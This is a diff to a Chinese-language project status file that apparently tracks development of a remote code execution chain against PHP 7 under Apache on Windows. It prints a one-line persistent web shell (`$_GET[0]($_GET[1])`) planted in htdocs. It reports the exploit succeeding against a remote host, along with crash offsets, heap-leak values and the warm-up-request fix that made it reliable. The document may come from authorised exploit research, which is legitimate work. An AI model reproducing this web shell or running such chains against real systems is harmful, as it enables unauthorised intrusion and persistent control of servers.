@@ -12,8 +12,16 @@
 - **结果**：无调试器纯 HTTP 命令执行；写入并驻留 27 B 调度器 `htdocs/z.php`（`<?php $_GET[0]($_GET[1]);?>`），`http://127.0.0.1:8080/z.php?0=system&1=whoami` 在 Apache 重启后仍可执行。
 - **脚本**：`win/e94_chain.py --use-leak-h --no-debugger`；配置生成 `win/setup_replica_config.py` + `win/apache_2466.conf.template`；调用辅助 `win/shell_call.py`。依赖：`win/a1_tune.py`、`win/a1_dbg.py`、`win/run_b1.py`、`win/old_exact_ref38.py`、`win/remote_shape.py`。
 - **详细文档**：`docs/PURE_HTTP_SHELL_2026-12-20.md`（环境、参数、反解公式、复现步骤、证据、失败模式）；`docs/FINDINGS_2026-12-20.md`、`docs/STATUS_2026-12-20.md`、`docs/EXPERIMENT_LEDGER.md`。
-- **边界**：以上仅本地同构建靶场；远端 `10.1.175.238:80` 在 2026-12-20 16:01 UTC TCP 超时，未取得远端 shell。
+- **边界**：以上为本地同构建靶场；旧远端 `10.1.175.238:80` 在 2026-12-20 16:01 UTC TCP 超时（见下方 2026-12-21 更新：新远端 `100.64.0.6` 已复现成功）。
 - **注意**：下面第 1–9 节记录的是更早的 **4M/8M** 方案（`/cons/trig.php`、8000 个 A 的 `session.name`、调试器解析地址），与本节 128M 纯 HTTP 路线的参数不同，不要混用。
+
+## 2026-12-21 更新：远端 100.64.0.6 纯 HTTP 复现成功
+
+- **状态 `[OK]`**：远端 `EQ59@100.64.0.6`（Windows 11 x64，`DESKTOP-0NCA0IO`）用同一脚本 `win/e94_chain.py --no-debugger --use-leak-h` 纯 HTTP 取得命令执行；run `r4` 读回 `MARKER ...\rverify b'remote-ok\r\n'`，`r5`/`r6` 写出 27 B `htdocs/z.php`，`z.php?0=system&1=whoami` → `desktop-0nca0io\eq59`。
+- **“本地通、远端不通”的根因**：本地 `remote_shape.start_httpd()` 的探活请求是 `GET /trig.php`，而本地 `htdocs/trig.php` = `<?php session_start(); echo "ok"; ?>`，等于每个 worker 在 A1 之前先跑一次 **session 预热请求**。远端 htdocs 当时没有 `trig.php`，探活 404、不执行 PHP，A1 成了该 worker 的第一次 session 请求；堆状态分叉后，B1 在 shutdown 阶段 `zend_ini_deactivate` 崩溃（`php7ts+0x49d07`，ini entry 指针 `0xffffffff`），Apache 重启 worker，B1 泄漏反解出的 `A2_H` 属于已死进程，A2/B2 全部落空。
+- **修复**：把 38 B 的 `trig.php` 复制到远端 htdocs 根；之后 B1 后 worker PID 稳定（`pidprobe3` 8712→8712），泄漏恢复本地形态（`hits=86`、`ht_off=971136`），r4/r5/r6 连续三次成功。
+- **已排除**：路径长度（远端搬到与本地等长路径仍崩）；环境变量数量（本地用远端 51 个变量启动仍存活）；`php7ts.dll` / `php.ini` SHA256 与本地相同，`.htaccess` 内容相同。
+- **详细文档**：`docs/REMOTE_100_64_0_6_2026-12-21.md`；证据 `evidence/remote_r4_run.txt`、`remote_r5_run.txt`、`remote_r6_run.txt`、`remote_pidprobe2_before_trig.txt`、`remote_pidprobe3_after_trig.txt`。
 
 ## TL;DR
 
